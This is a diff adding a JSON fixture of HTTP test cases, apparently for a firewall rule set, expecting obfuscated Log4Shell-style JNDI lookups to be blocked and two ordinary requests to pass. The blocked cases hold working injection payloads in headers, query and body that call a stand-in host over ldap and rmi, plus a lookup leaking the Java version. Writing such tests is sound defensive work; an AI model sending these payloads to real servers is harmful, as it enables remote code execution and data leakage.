@@ -1,0 +1,64 @@
+[
+  {
+    "name": "nested lower lookups in User-Agent",
+    "expect": "block",
+    "method": "GET",
+    "uri": "/",
+    "headers": {
+      "User-Agent": "${${lower:j}ndi:${lower:l}${lower:d}a${lower:p}://x.example/a}"
+    }
+  },
+  {
+    "name": "default-value obfuscation in a header",
+    "expect": "block",
+    "method": "GET",
+    "uri": "/api/status",
+    "headers": {
+      "X-Api-Version": "${${::-j}${::-n}${::-d}${::-i}:${::-r}${::-m}${::-i}://x.example/a}"
+    }
+  },
+  {
+    "name": "env default in url-encoded query",
+    "expect": "block",
+    "method": "GET",
+    "uri": "/search?q=%24%7Benv%3AFOO%3A-j%7Dndi%3Aldap%3A%2F%2Fx.example%2Fa%7D"
+  },
+  {
+    "name": "data-leaking lookup in a cookie",
+    "expect": "block",
+    "method": "GET",
+    "uri": "/",
+    "headers": {
+      "Cookie": "theme=${java:version}"
+    }
+  },
+  {
+    "name": "unicode-escaped JSON body",
+    "expect": "block",
+    "method": "POST",
+    "uri": "/api/users",
+    "headers": {
+      "Content-Type": "application/json"
+    },
+    "body": "{\"name\":\"\\u0024\\u007bjndi:ldap://x.example/a}\"}"
+  },
+  {
+    "name": "price and template placeholder",
+    "expect": "pass",
+    "method": "POST",
+    "uri": "/api/messages",
+    "headers": {
+      "Content-Type": "application/json"
+    },
+    "body": "{\"template\":\"Hello ${name}\",\"price\":\"$12.00\"}"
+  },
+  {
+    "name": "normal search",
+    "expect": "pass",
+    "method": "GET",
+    "uri": "/search?q=price%20%2412.00&sort=asc",
+    "headers": {
+      "User-Agent": "Mozilla/5.0 (Macintosh; Intel Mac OS X 14_0) AppleWebKit/605.1.15"
+    }
+  }
+]
